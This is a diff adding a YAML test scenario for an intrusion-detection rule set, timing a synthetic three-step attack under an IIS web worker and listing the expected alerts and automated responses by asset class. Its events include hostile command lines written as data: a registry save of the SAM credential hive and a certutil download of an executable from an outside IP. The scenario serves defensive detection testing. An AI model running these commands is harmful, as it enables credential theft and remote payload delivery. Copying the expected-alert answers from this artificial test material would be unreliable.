@@ -1,0 +1,33 @@
+# Synthetic scenario (review 3, cross-cutting rule 6: windows, boundary). Three distinct kill-chain stages
+# under the web worker at 0 s (discovery), 119 s (credential) and 121 s (download). Their span is 121 s: no 120 s
+# window - sliding or session - holds all three, so AIA-02 must NOT fire (the review's "0/119/121" example falls
+# outside the window; the sliding-window defect is exercised by atk24). Other rules may fire (informational).
+# 2026-12-13 (SPEC "High = sequence"): the 120 s AIA-02 High is superseded. VERIFY (0 s), PRIVESC (119 s) and DOWNLOAD
+# (121 s) are three distinct steps inside one sliding 60-min window: AIA-SEQ High at 121 s; AIA-02 is the Medium step
+# signal of each step. The 60-min boundary is exercised by atk41 (0 / 20 / 40 min, inside) and atk42 (0 / 35 / 70 min).
+id: atk25_stage_chain_121s
+kind: attack
+title: Former AIA-02 boundary (0/119/121 s) - now three distinct steps in 121 s = AIA-SEQ High (60-min window)
+provenance:
+  - 'review 3 (Defender AIA-02 sliding-window finding; boundary pinned)'
+seed: 2525
+domain: corp.example.org
+assets:
+  - {host: web25, ip: 192.0.2.75, site: apps25.example.org, class: C, role: iis, os: WindowsServer2019}
+events:
+  - {t: 0, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c whoami /all', step: VERIFY}
+  - {dt: 0.05, type: process_create, image: whoami.exe, parent_image: cmd.exe, cmdline: 'whoami  /all'}
+  - {t: 119.05, type: process_create, image: reg.exe, parent_image: w3wp.exe, cmdline: 'reg.exe save HKLM\SAM C:\Windows\Temp\s.hiv', step: PRIVESC}
+  - {t: 121.1, type: process_create, image: certutil.exe, parent_image: w3wp.exe, cmdline: 'certutil.exe -urlcache -split -f http://198.51.100.25/t.exe C:\Windows\Temp\t.exe', step: DOWNLOAD}
+expected:
+  aia:
+    - {id: AIA-SEQ, confidence: High, via: [edr], strict: true}
+    - {id: AIA-02, confidence: Medium, via: [edr]}
+  top_confidence: High
+  target_class: C
+  response:
+    A: 'auto: block IP (no expiry, human release), kill process, quarantine file; page now; isolation human-approved (<15 min)'
+    B: 'auto: block IP, kill process tree, quarantine file, recycle app pool; isolation one-click'
+    C: 'auto-isolate + block IP + collect investigation package'
+    D: 'auto-isolate + block IP'
+    E: 'auto-isolate'
